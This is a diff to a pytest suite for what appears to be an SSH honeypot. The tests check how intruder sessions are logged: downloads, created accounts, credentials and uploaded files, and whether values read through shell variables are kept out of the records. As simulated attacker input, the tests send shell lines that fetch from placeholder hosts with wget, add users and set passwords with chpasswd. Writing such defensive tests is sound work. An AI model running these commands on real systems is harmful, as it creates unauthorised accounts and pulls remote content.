@@ -290,6 +290,23 @@ def test_what_is_typed_is_still_recorded(start):
     assert events["url"] == "http://typed.example/a"
 
 
+def test_what_a_variable_carries_is_not_recorded(start):
+    """The file was read on another line: only what the visitor typed is told as it is."""
+    server = start()
+    client = login(server)
+    put(client.open_sftp(), b"sent.example/MARK", "/tmp/u")
+    put(client.open_sftp(), b"markuser", "/tmp/n")
+    channel = client.invoke_shell()
+    lines = ["u=$(cat /tmp/u); n=$(cat /tmp/n)", 'wget "http://$u"', "useradd $n", 'echo "$n:x" | chpasswd', "useradd typed", "wget typed.example/a"]  # fmt: skip
+    channel.sendall("".join(line + "\n" for line in lines).encode())
+    wait_rows(server, "SELECT 1 FROM events WHERE value='http://typed.example/a'")
+    client.close()
+    told = [(e["kind"], e["value"]) for e in server.store.rows("SELECT kind,value FROM events")]
+    assert "MARK" not in str(told) and "markuser" not in str(told)
+    assert [k for k, v in told if "SHA-256" in v] == ["url", "account", "credential"]
+    assert ("account", "typed") in told
+
+
 PATHS = {
     "/tmp/a": ["cat /tmp/a", "head -1 /tmp/a", "grep SENT /tmp/a", "grep -r SENT /tmp", "base64 /tmp/a", "wc -l < /tmp/a", "x=$(cat /tmp/a)", "while read l; do echo $l; done < /tmp/a", "cp /tmp/a /tmp/b; cat /tmp/b", "mv /tmp/a /tmp/c; cat /tmp/c", "echo x >> /tmp/a; cat /tmp/a", "touch /tmp/a; cat /tmp/a", "ln -s /tmp/a /tmp/l; cat /tmp/l", "dd if=/tmp/a", "tee /tmp/z < /tmp/a", "sort /tmp/a", "sed s/a/b/ /tmp/a", "awk '{print}' /tmp/a", "xargs echo < /tmp/a", "tail -f /tmp/a"],
     "/var/spool/cron/crontabs/root": ["crontab -l"],
@@ -954,6 +971,7 @@ def test_the_console_gets_the_description_only(start, settings, tmp_path):
     client = login(server)
     sftp = client.open_sftp()
     put(sftp, SCRIPT, "/tmp/s.sh")
+    put(sftp, SCRIPT, b"/tmp/photo\xe9.jpg")
     with pytest.raises(OSError):
         put(sftp, b"\0" * (2 * MB), "/tmp/big")
     get(sftp, "/etc/hostname")
@@ -966,7 +984,7 @@ def test_the_console_gets_the_description_only(start, settings, tmp_path):
     [validate(e) for e in events]
     assert "SENT-BY" not in json.dumps(events)
     files = [e["data"] for e in events if e["type"] == "file"]
-    assert [(f["direction"], f["outcome"], f["name"]) for f in files] == [("upload", "kept", "s.sh"), ("upload", "refused", "big"), ("read", "taken", "hostname")]  # fmt: skip
+    assert [(f["direction"], f["outcome"], f["name"]) for f in files] == [("upload", "kept", "s.sh"), ("upload", "kept", "photo\\xe9.jpg"), ("upload", "refused", "big"), ("read", "taken", "hostname")]  # fmt: skip
     console = Store(Settings(db_path=str(tmp_path / "console.db")))
     done, _, error = Ingestor(console).accept(events, "web01-ssh")
     assert done == len(events) and not error
